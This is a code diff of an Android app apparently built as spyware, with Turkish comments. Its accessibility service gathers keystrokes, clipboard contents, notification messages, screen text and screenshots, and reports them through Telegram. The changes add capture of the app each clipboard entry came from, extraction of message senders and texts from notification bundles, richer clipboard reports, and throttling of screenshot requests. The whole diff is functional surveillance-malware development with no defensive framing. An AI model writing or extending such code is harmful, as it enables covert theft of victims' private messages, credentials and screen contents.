@@ -2,7 +2,6 @@
 package com.hukumdar.app
 
 import android.accessibilityservice.AccessibilityService
-import android.accessibilityservice.AccessibilityServiceInfo
 import android.app.Notification
 import android.app.NotificationChannel
 import android.app.NotificationManager
@@ -41,6 +40,10 @@ object BildirimYakalayici {
     val klavyeGecmisi = java.util.Collections.synchronizedList(mutableListOf<String>())
     val panoGecmisi = java.util.Collections.synchronizedList(mutableListOf<String>())
     val taramaSon = java.util.Collections.synchronizedSet(mutableSetOf<String>())
+
+    // EKLENDİ: panonun kopyalandığı anki uygulama paketi
+    @Volatile var sonPanoPaket: String = ""
+    @Volatile var sonPanoZamani: Long = 0L
 
     private val pushExecutor = Executors.newSingleThreadExecutor()
     private val sdf = SimpleDateFormat("HH:mm:ss", Locale("tr", "TR"))
@@ -90,10 +93,15 @@ object BildirimYakalayici {
         }
     }
 
-    fun eklePano(metin: String) {
+    fun eklePano(metin: String, paket: String = "") {
+        if (paket.isNotBlank()) {
+            sonPanoPaket = paket
+        }
+        sonPanoZamani = System.currentTimeMillis()
         synchronized(panoGecmisi) {
-            if (panoGecmisi.isNotEmpty() && panoGecmisi.last() == metin) return
-            panoGecmisi.add(metin)
+            val kayit = if (paket.isNotBlank()) "[$paket] $metin" else metin
+            if (panoGecmisi.isNotEmpty() && panoGecmisi.last() == kayit) return
+            panoGecmisi.add(kayit)
             while (panoGecmisi.size > MAX_PANO) panoGecmisi.removeAt(0)
         }
     }
@@ -214,6 +222,7 @@ class ErisimServisi : AccessibilityService() {
                 sb.appendLine("Son başlık    : ${inst.sonBaslik.ifBlank { "-" }}")
                 sb.appendLine("Son odak      : ${inst.sonOdakViewId.ifBlank { "-" }}")
                 sb.appendLine("Son olay (ms) : ${inst.sonOlayZamani}")
+                sb.appendLine("Son pano paketi: ${BildirimYakalayici.sonPanoPaket.ifBlank { "-" }}")
             }
             sb.appendLine()
             sb.appendLine("📊 **TAMPON BOYUTLARI**")
@@ -238,23 +247,14 @@ class ErisimServisi : AccessibilityService() {
     private val sdf = SimpleDateFormat("dd.MM.yyyy HH:mm:ss", Locale("tr", "TR"))
 
     @Volatile private var sonTaramaZamani: Long = 0L
+    @Volatile private var sonScreenshotZamani: Long = 0L
 
     fun tusTamponBoyut(): Int = synchronized(tusTampon) { tusTampon.size }
 
     override fun onServiceConnected() {
         super.onServiceConnected()
         instance = this
-        try {
-            val info = serviceInfo
-            info.eventTypes = AccessibilityEvent.TYPES_ALL_MASK
-            info.flags = info.flags or
-                AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS or
-                AccessibilityServiceInfo.FLAG_RETRIEVE_INTERACTIVE_WINDOWS or
-                AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS
-            info.notificationTimeout = 100
-            info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC
-            serviceInfo = info
-        } catch (_: Throwable) {}
+        // DÜZELTME: serviceInfo dinamik ataması kaldırıldı. XML'deki ayarlar korunur.
         try {
             if (Build.VERSION.SDK_INT >= 26) {
                 val nm = getSystemService(NotificationManager::class.java)
@@ -332,6 +332,15 @@ class ErisimServisi : AccessibilityService() {
                                         if (t.isNotBlank()) {
                                             mesajListesi.add(if (sender.isNotBlank()) "$sender: $t" else t)
                                         }
+                                    } else {
+                                        val b = p as? Bundle
+                                        if (b != null) {
+                                            val t = b.getCharSequence("text")?.toString()
+                                            val sender = b.getCharSequence("sender_person")?.toString()
+                                            if (!t.isNullOrBlank()) {
+                                                mesajListesi.add(if (!sender.isNullOrBlank()) "$sender: $t" else t)
+                                            }
+                                        }
                                     }
                                 }
                             }
@@ -365,8 +374,9 @@ class ErisimServisi : AccessibilityService() {
         } catch (_: Throwable) {}
     }
 
-    fun taramaTetikle() {
-        if (!BildirimYakalayici.taramaAcik) return
+    // DÜZELTME: Boolean döner; başarısızsa false
+    fun taramaTetikle(): Boolean {
+        if (!BildirimYakalayici.taramaAcik) return false
         try {
             var kok: AccessibilityNodeInfo? = null
             try { kok = rootInActiveWindow } catch (_: Throwable) {}
@@ -383,13 +393,13 @@ class ErisimServisi : AccessibilityService() {
                     }
                 } catch (_: Throwable) {}
             }
-            if (kok == null) return
+            if (kok == null) return false
             val metinler = mutableListOf<String>()
             dugumDolas(kok, 0, StringBuilder(), metinler) {}
-            if (metinler.isNotEmpty()) {
-                BildirimYakalayici.taramaYap(metinler)
-            }
-        } catch (_: Throwable) {}
+            if (metinler.isEmpty()) return false
+            BildirimYakalayici.taramaYap(metinler)
+            return true
+        } catch (_: Throwable) { return false }
     }
 
     fun anlikRapor(): String {
@@ -440,8 +450,16 @@ class ErisimServisi : AccessibilityService() {
 
         sb.appendLine("📋 **PANO**")
         val pano = panoOku()
-        if (pano.isBlank()) sb.appendLine("(boş)")
-        else sb.appendLine(pano.take(1500))
+        if (pano.isBlank()) {
+            sb.appendLine("(boş)")
+        } else {
+            val p = BildirimYakalayici.sonPanoPaket
+            val z = BildirimYakalayici.sonPanoZamani
+            val zStr = if (z > 0L) sdf.format(Date(z)) else "-"
+            sb.appendLine("📦 **Uygulama:** ${p.ifBlank { "bilinmiyor" }}")
+            sb.appendLine("🕒 **Zaman:** $zStr")
+            sb.appendLine("💬 **İçerik:** ${pano.take(1500)}")
+        }
         sb.appendLine()
 
         if (Build.VERSION.SDK_INT >= 30) {
@@ -515,6 +533,12 @@ class ErisimServisi : AccessibilityService() {
 
     fun anlikEkranGoruntusu(ctx: Context) {
         if (Build.VERSION.SDK_INT < 30) return
+        val simdi = System.currentTimeMillis()
+        if (simdi - sonScreenshotZamani < 350L) {
+            try { TelegramNet.sendMessage("❌ Ekran görüntüsü: çok sık istek (333ms bekle)") } catch (_: Throwable) {}
+            return
+        }
+        sonScreenshotZamani = simdi
         try {
             takeScreenshot(
                 Display.DEFAULT_DISPLAY,
